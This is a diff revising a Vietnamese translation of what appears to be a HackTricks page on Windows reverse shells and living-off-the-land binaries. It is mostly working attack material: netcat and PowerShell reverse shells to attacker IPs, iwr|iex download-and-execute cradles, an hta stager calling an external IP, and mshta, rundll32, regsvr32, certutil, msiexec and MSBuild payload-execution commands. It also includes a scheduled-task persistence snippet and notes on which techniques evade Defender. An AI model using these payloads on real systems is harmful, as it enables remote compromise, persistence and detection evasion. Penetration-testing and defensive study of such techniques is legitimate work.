@@ -2,12 +2,12 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Lolbas
+## LOLBAS
 
-Trang [lolbas-project.github.io](https://lolbas-project.github.io/) dành cho Windows, tương tự như [https://gtfobins.github.io/](https://gtfobins.github.io/) dành cho Linux.<sup>[[13]](#references)[[14]](#references)</sup>
-Windows sử dụng access token và đặc quyền để bảo vệ tiến trình, còn Windows 11 cũng có lệnh `sudo` tùy chọn.<sup>[[11]](#references)[[12]](#references)</sup> Sẽ hữu ích nếu biết **cách** một số **tệp nhị phân** có thể bị (lạm) dụng để thực hiện những hành động không ngờ tới, chẳng hạn như **thực thi mã tùy ý**.<sup>[[13]](#references)</sup>
+Trang [lolbas-project.github.io](https://lolbas-project.github.io/) dành cho Windows, cũng như [https://gtfobins.github.io/](https://gtfobins.github.io/) dành cho Linux.<sup>[[13]](#references)[[14]](#references)</sup>
+Windows sử dụng mã thông báo truy cập và đặc quyền để bảo mật tiến trình, và Windows 11 cũng có lệnh `sudo` tùy chọn.<sup>[[11]](#references)[[12]](#references)</sup> Bạn nên biết **cách** một số **tệp nhị phân** có thể bị lợi dụng để thực hiện những hành động bất ngờ, chẳng hạn như **thực thi mã tùy ý**.<sup>[[13]](#references)</sup>
 
-Các payload reverse shell cơ bản cho Windows được tập hợp dưới đây cũng được ghi lại trong các bảng ghi nhớ HighOn.Coffee và PayloadsAllTheThings; hãy điều chỉnh đường dẫn và các trình thông dịch đã cài đặt cho phù hợp với mục tiêu.<sup>[[1]](#references)[[4]](#references)</sup>
+Các payload reverse shell Windows cơ bản được tổng hợp bên dưới cũng được ghi lại trong các cheat sheet của HighOn.Coffee và PayloadsAllTheThings; hãy điều chỉnh đường dẫn và trình thông dịch đã cài đặt cho mục tiêu.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -17,7 +17,7 @@ nc.exe -e cmd.exe <Attacker_IP> <PORT>
 
 ## NCAT
 
-máy nạn nhân
+nạn nhân
 
 ```
 ncat.exe <Attacker_IP> <PORT>  -e "cmd.exe /c (cmd.exe  2>&1)"
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) là một giải pháp thay thế Netcat có tính di động và bảo mật**. Công cụ này hoạt động trên các hệ thống giống Unix và Win32. Với các tính năng như mã hóa mạnh, thực thi chương trình, tùy chỉnh cổng nguồn và tự động kết nối lại liên tục, sbd cung cấp một giải pháp linh hoạt cho giao tiếp TCP/IP. Đối với người dùng Windows, có thể sử dụng phiên bản sbd.exe từ bản phân phối Kali Linux để thay thế Netcat một cách đáng tin cậy.<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) là một giải pháp thay thế Netcat có tính di động và bảo mật**. Công cụ này hoạt động trên các hệ thống giống Unix và Win32. Với các tính năng như mã hóa mạnh, thực thi chương trình, tùy chỉnh cổng nguồn và tự động kết nối lại liên tục, sbd cung cấp giải pháp linh hoạt cho giao tiếp TCP/IP. Người dùng Windows có thể dùng phiên bản sbd.exe từ bản phân phối Kali Linux làm giải pháp thay thế Netcat đáng tin cậy.<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -96,7 +96,7 @@ openssl s_client -quiet -connect <ATTACKER_IP>:<PORT1>|/bin/bash|openssl s_clien
 openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_client -quiet -connect <ATTACKER_IP>:<PORT2>
 ```
 
-## Powershell
+## PowerShell
 
 ```bash
 powershell -exec bypass -c "(New-Object Net.WebClient).Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;iwr('http://10.2.0.5/shell.ps1')|iex"
@@ -105,27 +105,27 @@ Start-Process -NoNewWindow powershell "IEX(New-Object Net.WebClient).downloadStr
 echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/PowerUp.ps1') | powershell -noprofile
 ```
 
-Tiến trình thực hiện lệnh gọi mạng: **powershell.exe**\
-Payload được ghi xuống đĩa: **KHÔNG** (_ít nhất là tôi không tìm thấy ở đâu bằng procmon !_).<sup>[[5]](#references)</sup>
+Tiến trình thực hiện cuộc gọi mạng: **powershell.exe**\
+Payload được ghi vào đĩa: **KHÔNG** (_ít nhất là tôi không tìm thấy ở đâu bằng procmon !_).<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-Tiến trình thực hiện lệnh gọi mạng: **svchost.exe**\
-Payload được ghi xuống đĩa: **bộ nhớ đệm cục bộ của WebDAV client**.<sup>[[5]](#references)</sup>
+Tiến trình thực hiện cuộc gọi mạng: **svchost.exe**\
+Payload được ghi vào đĩa: **bộ nhớ đệm cục bộ của ứng dụng khách WebDAV**.<sup>[[5]](#references)</sup>
 
-**Lệnh một dòng:**
+**Một dòng:**
 
 ```bash
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**Tìm hiểu thêm về các shell Powershell khác nhau ở cuối tài liệu này**
+**Tìm hiểu thêm về các shell PowerShell ở cuối tài liệu này**
 
 ## Mshta
 
-- [Từ đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Tại đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 mshta vbscript:Close(Execute("GetObject(""script:http://webserver/payload.sct"")"))
@@ -145,11 +145,11 @@ mshta \\webdavserver\folder\payload.hta
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**Bạn có thể tải xuống và thực thi Koadic zombie rất dễ dàng bằng stager hta**.<sup>[[3]](#references)</sup>
+**Bạn có thể dễ dàng tải xuống và thực thi một Koadic zombie bằng stager hta**.<sup>[[3]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="hta-example"></span>Ví dụ hta
+#### <span class="translation-source-anchor" id="hta-example"></span>ví dụ hta
 
-[**Từ đây**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
+[**Tại đây**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
 
 ```xml
 <html>
@@ -168,7 +168,7 @@ mshta \\webdavserver\folder\payload.hta
 
 #### **mshta - sct**
 
-[**Từ đây**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
+[**Tại đây**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
 
 ```xml
 <?XML version="1.0"?>
@@ -199,13 +199,13 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**Bị trình phòng thủ phát hiện**
+**Bị Defender phát hiện**
 
 ## **Rundll32**
 
 [**Ví dụ DLL hello world**](https://github.com/carterjones/hello-world-dll)
 
-- [Từ đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Tại đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 rundll32 \\webdavserver\folder\payload.dll,entrypoint
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Bị hệ thống phòng thủ phát hiện**
+**Bị Defender phát hiện**
 
 **Rundll32 - sct**
 
-Sử dụng lại scriptlet được trình bày trong phần [mshta - sct](#mshta-sct); chú thích ở đầu scriptlet chứa lệnh khởi chạy `rundll32.exe` tương ứng.<sup>[[8]](#references)</sup>
+Tái sử dụng scriptlet được trình bày trong phần [mshta - sct](#mshta-sct); phần chú thích ở đầu có chứa lệnh khởi chạy `rundll32.exe` tương ứng.<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -242,7 +242,7 @@ rundll32.exe javascript:"\..\mshtml, RunHTMLApplication ";x=new%20ActiveXObject(
 
 ## Regsvr32
 
-- [Từ đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Tại đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Bị công cụ phòng thủ phát hiện**
+**Bị Defender phát hiện**
 
-#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – thực thi hàm export tùy ý của DLL bằng đối số /i (kiểm soát điều kiện thực thi và duy trì hiện diện)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – xuất DLL tùy ý bằng đối số /i (kiểm soát truy cập và duy trì bám trụ)
 
-Ngoài việc tải các scriptlet từ xa (`scrobj.dll`), `regsvr32.exe` còn tải một DLL cục bộ và gọi các hàm export `DllRegisterServer`/`DllUnregisterServer` của nó. Các trình tải tùy chỉnh thường lạm dụng cơ chế này để thực thi mã tùy ý trong khi trà trộn dưới vỏ bọc một LOLBin đã được ký. Hai kỹ thuật đã được ghi nhận trong thực tế:<sup>[[6]](#references)</sup>
+Ngoài việc tải scriptlet từ xa (`scrobj.dll`), `regsvr32.exe` sẽ tải DLL cục bộ và gọi các hàm xuất `DllRegisterServer`/`DllUnregisterServer` của nó. Các trình tải tùy chỉnh thường xuyên lợi dụng cách này để thực thi mã tùy ý mà vẫn hòa lẫn vào một LOLBin đã được ký. Hai ghi chú về thủ đoạn được ghi nhận ngoài thực tế:<sup>[[6]](#references)</sup>
 
-- Đối số kiểm soát điều kiện thực thi: DLL sẽ thoát trừ khi một tùy chọn cụ thể được truyền qua `/i:<arg>`, chẳng hạn `/i:--type=renderer` để giả dạng các tiến trình con renderer của Chromium. Điều này giảm nguy cơ thực thi ngoài ý muốn và gây khó khăn cho sandbox.
-- Duy trì hiện diện: lên lịch chạy `regsvr32` để thực thi DLL ở chế độ im lặng, với đặc quyền cao và đối số `/i` bắt buộc, đồng thời ngụy trang thành một tác vụ cập nhật:
+- Tham số kiểm soát: DLL sẽ thoát nếu không được truyền một tham số cụ thể qua `/i:<arg>`, ví dụ `/i:--type=renderer` để giả dạng tiến trình con renderer của Chromium. Cách này giảm nguy cơ thực thi vô tình và gây khó khăn cho sandbox.
+- Duy trì hiện diện: lên lịch chạy `regsvr32` để chạy DLL ở chế độ im lặng với đặc quyền cao cùng tham số `/i` bắt buộc, ngụy trang thành tác vụ cập nhật:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ Ngoài việc tải các scriptlet từ xa (`scrobj.dll`), `regsvr32.exe` còn t
     -RunLevel Highest
   ```
 
-Xem thêm: Biến thể ClickFix chuyển nội dung clipboard sang PowerShell, triển khai trình nạp JS và sau đó duy trì quyền truy cập bằng `regsvr32`.<sup>[[6]](#references)</sup>
+Xem thêm: biến thể ClickFix dùng clipboard để đưa nội dung vào PowerShell, chuẩn bị một trình tải JS rồi duy trì hiện diện về sau bằng `regsvr32`.<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -306,25 +306,25 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**Bạn có thể tải xuống và thực thi một Koadic zombie rất dễ dàng bằng stager regsvr**.<sup>[[3]](#references)</sup>
+**Bạn có thể tải xuống và thực thi zombie Koadic rất dễ dàng bằng stager regsvr**.<sup>[[3]](#references)</sup>
 
 ## Certutil
 
 - [Từ đây](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
-Tải xuống một B64dll, giải mã rồi thực thi nó.<sup>[[5]](#references)</sup>
+Tải xuống B64dll, giải mã rồi thực thi.<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.dll & C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil /logfile= /LogToConsole=false /u payload.dll
 ```
 
-Tải xuống một B64exe, giải mã rồi thực thi nó.<sup>[[5]](#references)</sup>
+Tải xuống B64exe, giải mã rồi thực thi.<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**Bị hệ thống phòng thủ phát hiện**
+**Bị Defender phát hiện**
 
 ## **Cscript/Wscript**
 
@@ -338,7 +338,7 @@ powershell.exe -c "(New-Object System.NET.WebClient).DownloadFile('http://10.2.0
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > shell.vbs
 ```
 
-**Bị defender phát hiện**
+**Bị Defender phát hiện**
 
 ## PS-Bat
 
@@ -346,8 +346,8 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 \\webdavserver\folder\batchfile.bat
 ```
 
-Tiến trình thực hiện lệnh gọi mạng: **svchost.exe**\
-Payload được ghi xuống đĩa: **bộ nhớ đệm cục bộ của ứng dụng khách WebDAV**.<sup>[[5]](#references)</sup>
+Tiến trình thực hiện cuộc gọi mạng: **svchost.exe**\
+Payload được ghi vào đĩa: **bộ nhớ đệm cục bộ của ứng dụng khách WebDAV**.<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**Bị bên phòng thủ phát hiện**
+**Bị Defender phát hiện**
 
 ## **MSIExec**
 
@@ -369,7 +369,7 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-Nạn nhân:
+Victim:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
@@ -385,7 +385,7 @@ victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
 wmic os get /format:"https://webserver/payload.xsl"
 ```
 
-Tệp xsl ví dụ [từ đây](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
+Tệp xsl mẫu [tại đây](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
 
 ```xml
 <?xml version='1.0'?>
@@ -411,8 +411,8 @@ Tệp xsl ví dụ [từ đây](https://gist.github.com/Arno0x/fa7eb036f6f45333b
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-Dự án này mô tả MSBuildShell là một môi trường chạy PowerShell có thể vượt qua cơ chế chỉ cho phép chạy các ứng dụng được phê duyệt và các hạn chế đối với `powershell.exe`, đồng thời cung cấp một shell tương tự PowerShell.<sup>[[16]](#references)</sup>\
-Chỉ cần tải tệp này xuống và thực thi: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
+Dự án này mô tả MSBuildShell như một máy chủ PowerShell có thể vượt qua danh sách cho phép ứng dụng và các hạn chế của `powershell.exe`, đồng thời cung cấp một shell tương tự PowerShell.<sup>[[16]](#references)</sup>\
+Chỉ cần tải xuống và thực thi: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
@@ -420,7 +420,33 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 **Không bị phát hiện**
 
-Một dự án C# độc hại cũng có thể chạy một [target MSBuild tại thời điểm thiết kế khi được mở trong Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), trước khi có ai đó chủ động gọi `MSBuild.exe` hoặc build dự án.<sup>[[28]](#references)</sup>
+Một dự án C# độc hại cũng có thể chạy [mục tiêu ở thời điểm thiết kế của MSBuild khi được mở trong Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), trước khi bất kỳ ai gọi rõ ràng `MSBuild.exe` hoặc xây dựng dự án.<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Tác vụ .NET biên dịch sẵn
+
+Thay vì nhúng C# nội tuyến vào dự án, hãy đăng ký một **DLL tác vụ biên dịch sẵn** bằng `UsingTask`.<sup>[[29]](#references)</sup> Lớp được tham chiếu phải triển khai `Microsoft.Build.Framework.ITask`, thường bằng cách kế thừa từ `Microsoft.Build.Utilities.Task` và ghi đè `Execute()`. Một DLL .NET bất kỳ là chưa đủ.<sup>[[30]](#references)</sup>
+
+Netskope đã ghi lại tệp dự án sau (`NovosUpdater.csproj`) cùng với tệp thực thi MSBuild .NET Framework có chữ ký của Microsoft được đổi tên (`NovosUpdater.exe`) và DLL tác vụ của nó trong một thư mục mà người dùng có quyền ghi. Mục tiêu gọi tác vụ dựa trên DLL mà không cần phần thân `CodeTaskFactory` nội tuyến.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+Lệnh gọi được ghi lại sử dụng tệp thực thi MSBuild đã đổi tên:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Tải assembly:** `AssemblyFile` tương đối được phân giải dựa trên thư mục của tệp dự án hoặc tệp targets khai báo `UsingTask`, **không phải thư mục hiện tại của shell**. Chỉ đăng ký thôi thì chưa tải assembly. MSBuild tải assembly khi tác vụ được sử dụng lần đầu.<sup>[[29]](#references)</sup>
+
+**Thời gian chạy và kiến trúc:** `Runtime="CLR4"` yêu cầu MSBuild của .NET Framework. Phiên bản .NET của MSBuild được `dotnet build` sử dụng không thể chạy các tác vụ `CLR4`. Nếu engine đang chạy không đáp ứng thời gian chạy hoặc kiến trúc được yêu cầu, MSBuild có thể sử dụng một tiến trình máy chủ tác vụ riêng thay vì thực thi tác vụ trong cùng tiến trình.<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
@@ -430,7 +456,7 @@ Biên dịch mã C# trên máy của nạn nhân.<sup>[[17]](#references)[[18]](
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-Bạn có thể tải một reverse shell C# cơ bản tại đây: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+Bạn có thể tải xuống một reverse shell C# cơ bản tại đây: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **Không bị phát hiện**
 
@@ -442,7 +468,7 @@ Bạn có thể tải một reverse shell C# cơ bản tại đây: [https://gis
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\folder\payload.dll
 ```
 
-**Tôi chưa thử cách này**
+**Tôi chưa thử**
 
 [**https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182**](https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182).<sup>[[2]](#references)</sup>
 
@@ -454,7 +480,7 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\fol
 odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 ```
 
-**Tôi chưa thử nó**
+**Tôi chưa thử**
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
@@ -464,37 +490,37 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-Trong thư mục **Shells**, có nhiều shell khác nhau. Để tải xuống và thực thi Invoke-_PowerShellTcp.ps1_, hãy tạo một bản sao của tập lệnh và thêm vào cuối tệp:<sup>[[19]](#references)</sup>
+Trong thư mục **Shells** có rất nhiều shell khác nhau. Để tải xuống và thực thi Invoke-_PowerShellTcp.ps1_ , hãy tạo bản sao tập lệnh rồi nối nội dung sau vào cuối tệp:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Bắt đầu cung cấp script qua một máy chủ web và thực thi nó trên máy của nạn nhân:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Khởi chạy máy chủ web để phục vụ tập lệnh, rồi thực thi tập lệnh trên máy của nạn nhân:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Defender không phát hiện mã này là mã độc (tính đến ngày 3/04/2019).
+Defender chưa phát hiện đây là mã độc (tính đến ngày 04/03/2019).
 
-**TODO: Kiểm tra các shell nishang khác**
+**CẦN LÀM: Kiểm tra các shell Nishang khác**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-Tải xuống, khởi chạy máy chủ web, khởi chạy trình lắng nghe và thực thi nó trên máy của nạn nhân:<sup>[[22]](#references)</sup>
+Tải xuống, khởi chạy máy chủ web, khởi động trình lắng nghe rồi thực thi trên máy của nạn nhân:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Defender không phát hiện mã này là mã độc (tính đến ngày 3/04/2019).
+Defender chưa phát hiện đây là mã độc (tính đến ngày 04/03/2019).
 
 **Các tùy chọn khác do powercat cung cấp:**
 
-Bind shell, reverse shell (TCP, UDP, DNS), chuyển hướng cổng, tải lên/tải xuống, tạo payload, cung cấp tệp...<sup>[[22]](#references)</sup>
+Shell bind, shell ngược (TCP, UDP, DNS), chuyển hướng cổng, tải lên/tải xuống, tạo tải trọng, phục vụ tệp...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,7 +543,7 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-Tạo một trình khởi chạy PowerShell, lưu nó vào một tệp, sau đó tải xuống và thực thi nó.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+Tạo trình khởi chạy PowerShell, lưu vào tệp, rồi tải xuống và thực thi.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
@@ -529,61 +555,64 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Tạo một phiên bản PowerShell của backdoor Metasploit bằng unicorn.<sup>[[24]](#references)</sup>
+Dùng unicorn để tạo phiên bản PowerShell của cửa hậu Metasploit.<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 ```
 
-Khởi chạy msfconsole bằng tệp resource đã tạo:<sup>[[24]](#references)</sup>
+Khởi chạy msfconsole với tài nguyên đã tạo:<sup>[[24]](#references)</sup>
 
 ```
 msfconsole -r unicorn.rc
 ```
 
-Khởi chạy một máy chủ web để cung cấp tệp _powershell_attack.txt_ và thực thi tệp đó trên máy nạn nhân:<sup>[[24]](#references)</sup>
+Khởi chạy máy chủ web phục vụ tệp _powershell_attack.txt_ và thực thi trên máy nạn nhân:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 ```
 
-**Bị phát hiện là mã độc**
+**Được phát hiện là mã độc**
 
 ## <span class="translation-source-anchor" id="more"></span>Thêm
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) là console PS được nạp sẵn một số module PS dùng cho tấn công (đã mã hóa)\
+Bảng điều khiển PS [PS>Attack](https://github.com/jaredhaight/PSAttack) có tải sẵn một số mô-đun PS phục vụ tấn công (đã mã hóa)\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-WinPWN](https://github.com/SecureThisShit/WinPwn) là console PS có một số module PS dùng cho tấn công và khả năng phát hiện proxy (IEX).<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) bảng điều khiển PS có một số mô-đun PS phục vụ tấn công và khả năng phát hiện proxy (IEX).<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Bảng tham khảo nhanh về reverse shell: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Các Gist trên GitHub của Arno0x](https://gist.github.com/Arno0x)
-- [3] [Koadic – Framework điều khiển và kiểm soát qua COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Bảng tham khảo nhanh về reverse shell - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [1] [Bảng tra cứu shell ngược: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Gist trên GitHub của Arno0x](https://gist.github.com/Arno0x)
+- [3] [Koadic – Khung điều khiển và chỉ huy COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [Bảng tham khảo nhanh về Reverse Shell - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
 - [5] [Các lệnh một dòng trên Windows để tải payload từ xa và thực thi mã tùy ý](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research – Đằng sau bức màn Pure: Từ RAT đến công cụ tạo mã rồi đến người viết mã](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta – Ví dụ về thực thi ngược bằng HTA (Gist của Arno0x)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct – Ví dụ về scriptlet mshta/rundll32 (Gist của Arno0x)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct – Ví dụ về scriptlet Regsvr32 (Gist của Arno0x)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl – Ví dụ về stylesheet XSL cho WMIC (Gist của Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
-- [11] [Token truy cập – Ứng dụng Win32 (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
